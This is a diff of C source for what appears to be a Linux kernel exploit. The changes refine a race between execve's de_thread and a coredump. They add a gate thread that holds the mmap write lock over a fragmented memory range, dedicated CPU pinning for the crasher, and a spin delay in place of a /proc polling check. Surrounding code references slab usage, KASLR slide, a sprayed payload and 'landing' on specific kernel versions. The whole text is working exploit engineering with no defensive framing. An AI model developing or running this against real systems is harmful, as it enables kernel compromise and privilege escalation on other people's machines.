@@ -257,6 +257,18 @@ static struct cpu_layout g_cpus = {CPU_TRIG, CPU_TRIG, {1, 3, 3}, LOCKERS,
                                    {CPU_TRIG}, 1};
 /* Verified CPUs, ascending; and the `cpu <n>` diagnostic override (-1:none). */
 static int g_avail[TRACE_CPUS], g_n_avail;
+/* The rendezvous gate and the crasher get CPUs of their own: the gate must
+ * not be starved by the main target's spin on locker[0], and the crash must
+ * happen while the exec is still in de_thread. */
+static int g_gate_cpu = -1, g_crash_cpu = -1;
+/* The gate holds the mmap write lock with a dedicated fragmented range,
+ * larger than the lockers' one, so the hold covers de_thread reliably. */
+static unsigned g_gate_vmas = 8000;
+/* CPU-only delay between the crasher's release and execve: gives the
+ * coredump time to queue its write-lock request ahead of the exec's read. */
+static unsigned long g_gate_spin = 200000;
+static void *g_gate_base;
+static size_t g_gate_len;
 static int g_victim_pref = -1;
 static unsigned long long g_base;
 static unsigned long long g_slide;
@@ -331,7 +343,6 @@ static int wake_cpu(void)
 
 static void logf(const char *fmt, ...);
 static int task_state(int pid);
-static int task_wchan(int pid, char *buf, size_t cap);
 
 static void slab_usage(const char *tag)
 {
@@ -540,6 +551,26 @@ static void derive_cpus(void)
         logf("%s%d", i ? "," : "", g_cpus.spray[i]);
     logf(" (verified %d/%d)\n", g_n_avail, n_allowed);
     pin_role(g_cpus.log, "main");
+}
+
+/* The first verified CPU that is not the victim, the logger, a locker or
+ * `avoid`.  The gate and the crasher need a scheduling slot while the victim
+ * runs the exec and the lockers hold the mmap lock. */
+static int pick_free_cpu(int avoid)
+{
+    for (int i = 0; i < g_n_avail; i++)
+    {
+        int c = g_avail[i], used = 0;
+
+        if (c == g_cpus.victim || c == g_cpus.log || c == avoid)
+            continue;
+        for (int k = 0; k < g_cpus.n_locker; k++)
+            if (c == g_cpus.locker[k])
+                used = 1;
+        if (!used)
+            return c;
+    }
+    return g_cpus.log;
 }
 static unsigned u32(const unsigned char *b, size_t o)
 {
@@ -1317,6 +1348,32 @@ static int prepare_fragmented_range(void)
     return 0;
 }
 
+/* The gate's own fragmented range: mapped PROT_READ, mprotected PROT_NONE at
+ * the rendezvous.  A change of protection, so the walk is not a no-op. */
+static int prepare_gate_range(void)
+{
+    size_t len = (size_t)g_gate_vmas * PAGE;
+    int fd = (int)syscall(SYS_memfd_create, "gate-page", 1);
+    void *base;
+
+    if (fd < 0 || ftruncate(fd, PAGE))
+        return -1;
+    base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (base == MAP_FAILED)
+        return -1;
+    for (unsigned long i = 0; i < g_gate_vmas; i++)
+    {
+        void *want = (char *)base + i * PAGE;
+
+        if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
+            return -1;
+    }
+    close(fd);
+    g_gate_base = base;
+    g_gate_len = len;
+    return 0;
+}
+
 static int locker_fn(void *x)
 {
     int prot = PROT_NONE;
@@ -1336,9 +1393,8 @@ static int locker_fn(void *x)
 }
 static int gate_fn(void *x)
 {
-    unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
     (void)x;
-    pin_away(g_cpus.locker[slot % (unsigned)g_cpus.n_locker], g_cpus.victim,
+    pin_away(g_gate_cpu >= 0 ? g_gate_cpu : g_cpus.log, g_cpus.victim,
              "gate");
     while (!atomic_load(&g_gate_go))
         sched_yield();
@@ -1346,14 +1402,22 @@ static int gate_fn(void *x)
         struct timespec a, b;
         long us;
 
+        long rc;
+
         clock_gettime(CLOCK_MONOTONIC, &a);
         atomic_store(&g_gate_in, 1);
-        syscall(SYS_mprotect, g_frag_base, g_frag_len, PROT_NONE);
+        rc = syscall(SYS_mprotect, g_gate_base, g_gate_len, PROT_NONE);
         clock_gettime(CLOCK_MONOTONIC, &b);
         us = (long)(b.tv_sec - a.tv_sec) * 1000000 +
              (b.tv_nsec - a.tv_nsec) / 1000;
+        /* No log here: this is the release instant of the rendezvous (the
+         * parent reports the hold after the reap).  TIMER_GATE_DIAG restores
+         * an in-window line for a diagnostic run only (it is a syscall in the
+         * remaining window and costs the landing, like TIMER_CRASH_LOG). */
         atomic_store(&g_gate_hold_us, (int)us);
-        logf("[+] gate: held the write lock %ldus\n", us);
+        if (getenv("TIMER_GATE_DIAG"))
+            logf("[+] gate diag: rc=%ld errno=%d hold=%ldus\n", rc, errno,
+                 us);
     }
     while (!atomic_load(&g_stop))
         sched_yield();
@@ -1399,15 +1463,26 @@ static int crasher_fn(void *x)
     (void)x;
     /* Named so the parent can find the dumper to kill (TIMER_KILL_DUMP). */
     prctl(PR_SET_NAME, "ycrasher", 0, 0, 0);
-    pin_role(g_cpus.victim, "crasher");
-    while (!atomic_load(&g_crash_now))
-        sched_yield();
+    /* The rendezvous gate wants the crash to happen while the exec is still
+     * inside de_thread: run the crasher on its own CPU so it does not have to
+     * wait for the exec thread's slot on the victim CPU.  It parks on the
+     * gate's write lock before its zap, so the concurrent crash is safe. */
+    if (g_gate_env)
+        pin_away(g_crash_cpu >= 0 ? g_crash_cpu : g_cpus.log,
+                 g_cpus.victim, "crasher");
+    else
+        pin_role(g_cpus.victim, "crasher");
+    /* Both are setup, not part of the crash: do them before the release.
+     * After g_crash_now the only thing this thread may do is fault (the R3b.10
+     * window rule). */
     {
         struct rlimit rl = {CORE_LIMIT, CORE_LIMIT};
 
         (void)setrlimit(RLIMIT_CORE, &rl);
     }
     prctl(PR_SET_DUMPABLE, 1, 0, 0, 0);
+    while (!atomic_load(&g_crash_now))
+        sched_yield();
     /* The log must not add syscalls here: the crash has to beat de_thread's
      * zap of the thread group (see the R3 trigger record).  The layout line
      * carries the victim CPU this thread shares with the exec thread.
@@ -1501,33 +1576,19 @@ static void *exec_thread(void *x)
     }
     if (TRIGGER == TRIGGER_CORE_STATE)
     {
+        /* The window rule: from here to exec_mmap's check only the dance's
+         * own syscall is allowed.  The gate holds the mmap write lock across
+         * the crash, the crasher's coredump_wait queues as a writer on it,
+         * and this thread's de_thread() + exec_mmap read lock queue behind;
+         * the release order is enforced by the rwsem, not by polling the
+         * crasher's state (that poll was open/read/close + logf in the
+         * window and is gone). */
         atomic_store(&g_crash_now, 1);
+        /* CPU only (the window rule): let the crasher reach coredump_wait and
+         * queue its write request ahead of this thread's read request. */
         if (g_gate_env)
-        {
-            /* The ordering that makes the landing structural: the exec must
-             * not reach exec_mmap's read lock until the crasher is already
-             * queued on the mmap write lock.  The crasher blocks in
-             * coredump_wait's down_write_killable (TASK_KILLABLE = D), and
-             * rwsem serves that queued writer before the exec's later
-             * reader, so the zap's core_state is seen. */
-            int pid = atomic_load(&g_crasher_pid);
-            int blocked = 0;
-            char wch[96] = "";
-
-            for (int i = 0; i < 4000 && pid > 0; i++)
-            {
-                sched_yield();
-                if (task_state(pid) == 'D' &&
-                    task_wchan(pid, wch, sizeof wch) &&
-                    strstr(wch, "rwsem_down_write"))
-                {
-                    blocked = 1;
-                    break;
-                }
-            }
-            logf("[+] gate: crasher=%d blocked=%d wchan=%s\n", pid, blocked,
-                 wch);
-        }
+            for (volatile unsigned long i = 0; i < g_gate_spin; i++)
+                __asm__ volatile("" ::: "memory");
     }
     if (g_arm_w >= 0)
     {
@@ -1552,12 +1613,21 @@ static void run_target(void)
         pin_role(g_cpus.victim, "target");
     if (prepare_fragmented_range())
         _exit(110);
+    if (g_gate_env && prepare_gate_range())
+        _exit(117);
     for (int i = 0; i < LOCKERS; i++)
         if (spawn_vm_helper(locker_fn) < 0)
             _exit(111);
     if (TRIGGER == TRIGGER_CORE_STATE)
     {
-        int c = spawn_vm_helper(crasher_fn);
+        int c;
+
+        if (g_gate_env)
+        {
+            g_gate_cpu = pick_free_cpu(-1);
+            g_crash_cpu = pick_free_cpu(g_gate_cpu);
+        }
+        c = spawn_vm_helper(crasher_fn);
 
         if (c < 0)
             _exit(113);
@@ -1609,10 +1679,9 @@ static long now_ms(void)
     return (long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
 }
 
-/* The task-state letter from /proc/<pid>/stat, or 0.  The gate arm reads it
- * for the crasher: a 'D' after the crash is the TASK_KILLABLE block in
- * coredump_wait's down_write_killable (the first possible block in the dump
- * path; coredump_wait runs before the core file is opened). */
+/* The task-state letter from /proc/<pid>/stat, or 0.  The dump-kill arm reads
+ * it for the sentinel: a 'D' after the zap is the TASK_UNINTERRUPTIBLE block in
+ * exit_mm waiting for coredump_finish. */
 static int task_state(int pid)
 {
     char path[48], buf[512];
@@ -1633,28 +1702,6 @@ static int task_state(int pid)
     if (p && p[1] == ' ' && p[2])
         st = (unsigned char)p[2];
     return st;
-}
-
-/* The sleeping task's kernel symbol (/proc/<pid>/wchan).  The gate arm needs
- * the crasher blocked *on the mmap write lock*, not merely in D somewhere on
- * the way to it. */
-static int task_wchan(int pid, char *buf, size_t cap)
-{
-    char path[48];
-    int fd;
-    ssize_t n;
-
-    buf[0] = 0;
-    snprintf(path, sizeof path, "/proc/%d/wchan", pid);
-    fd = open(path, O_RDONLY);
-    if (fd < 0)
-        return 0;
-    n = read(fd, buf, cap - 1);
-    close(fd);
-    if (n <= 0)
-        return 0;
-    buf[n] = 0;
-    return 1;
 }
 
 struct kill_args { int target; int crasher; int sentinel; };
@@ -2207,6 +2254,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
             g_log_on_victim = atoi(e);
         if ((e = getenv("TIMER_GATE")))
             g_gate_env = atoi(e);
+        if ((e = getenv("TIMER_GATE_SPIN")))
+            g_gate_spin = strtoul(e, NULL, 10);
         /* The 5.10 (core_state) scheduling default, 2026-11-21: quiet victim
          * + no dump.  The killable path keeps its own (sched_yield) schedule
          * so the 6.1/6.6 behaviour is unchanged.  Env overrides both ways. */
@@ -2654,7 +2703,7 @@ static void run_plant(unsigned long long target, int tag, int mode,
             waitpid(T, &st, 0);
             logf("[-] plant%d exec succeeded (status=%d); retryable\n",
                  tag, si.si_status);
-            res->retry = 1;
+                res->retry = 1;
             free(payload);
             return;
         }
